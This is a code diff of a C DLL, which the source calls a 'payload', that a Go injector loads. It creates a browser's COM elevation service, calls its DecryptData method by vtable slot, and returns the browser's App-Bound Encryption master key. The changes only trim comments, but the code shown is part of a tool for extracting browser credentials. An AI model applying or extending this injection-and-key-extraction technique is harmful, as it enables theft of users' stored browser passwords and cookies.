@@ -14,9 +14,7 @@
 #define ENV_IDS_MAX 1024
 #define MAX_IIDS    4
 
-// AbeElevator is the elevation-service identity the Go browser table hands the
-// payload via HBD_ABE_IDS: the class to create, the IElevator IIDs to try newest
-// first, and the vtable slot of DecryptData. The payload no longer knows any browser.
+// AbeElevator is the identity Go sends in HBD_ABE_IDS, since only Go knows which channel a path belongs to.
 typedef struct {
     GUID         clsid;
     GUID         iids[MAX_IIDS];
@@ -51,9 +49,7 @@ BOOL WINAPI DllMain(HINSTANCE hInstance, DWORD dwReason, LPVOID lpReserved)
     return TRUE;
 }
 
-// DoExtractKey is the orchestrator: it handles COM init/uninit, delegates the
-// key-extraction work to extract_key_inner, and publishes either the master key
-// or a structured error into the scratch region the Go injector reads.
+// DoExtractKey reports through the scratch region the Go injector reads: the key on success, else an ABE_ERR_* code.
 static void DoExtractKey(BYTE *imageBase)
 {
     HRESULT initHr = CoInitializeEx(NULL, COINIT_APARTMENTTHREADED);
@@ -81,8 +77,6 @@ static void DoExtractKey(BYTE *imageBase)
     }
 }
 
-// extract_key_inner reads the elevator identity and the encrypted key from the
-// environment, creates the elevator, and hands the plaintext BSTR to the caller.
 static extract_result extract_key_inner(void)
 {
     extract_result r = {0, 0, ABE_ERR_OK, NULL};
@@ -126,8 +120,7 @@ static extract_result extract_key_inner(void)
         return r;
     }
 
-    // Browsers rotate their elevator interface across versions and deregister the
-    // old IID; the IID list is ordered newest first, so the first that answers wins.
+    // Browsers deregister an elevator IID when they rotate it, so the newest that still answers wins.
     IUnknown *pObj = NULL;
     HRESULT hr = E_FAIL;
     for (unsigned int i = 0; i < elevator.iidCount && !pObj; ++i) {
@@ -194,9 +187,7 @@ static BOOL Base64DecodeStack(const char *b64, BYTE *out_buf, DWORD *out_len)
                                  out_buf, out_len, &skip, &flags);
 }
 
-// ParseElevator reads the HBD_ABE_IDS blob: slot, IID count, the CLSID, then one
-// 16-byte GUID per IID. GUIDs are copied raw because Go lays them out in the same
-// byte order a Windows GUID occupies in memory.
+// ParseElevator reads the blob packElevator in abe_windows.go writes: slot, count, CLSID, IIDs.
 static BOOL ParseElevator(const BYTE *blob, DWORD len, AbeElevator *out)
 {
     if (len < 2 + sizeof(GUID)) {
@@ -219,8 +210,7 @@ static BOOL ParseElevator(const BYTE *blob, DWORD len, AbeElevator *out)
     return TRUE;
 }
 
-// CallDecryptDataBySlot calls DecryptData through its vtable slot, so the payload
-// need not declare each fork's full COM interface. The slot comes from the Go table.
+// CallDecryptDataBySlot calls through the vtable slot so the payload need not declare each fork's COM interface.
 static HRESULT CallDecryptDataBySlot(IUnknown *pObj, unsigned int vtblIndex,
                                       const BSTR bstrEnc, BSTR *pOut, DWORD *pErr)
 {
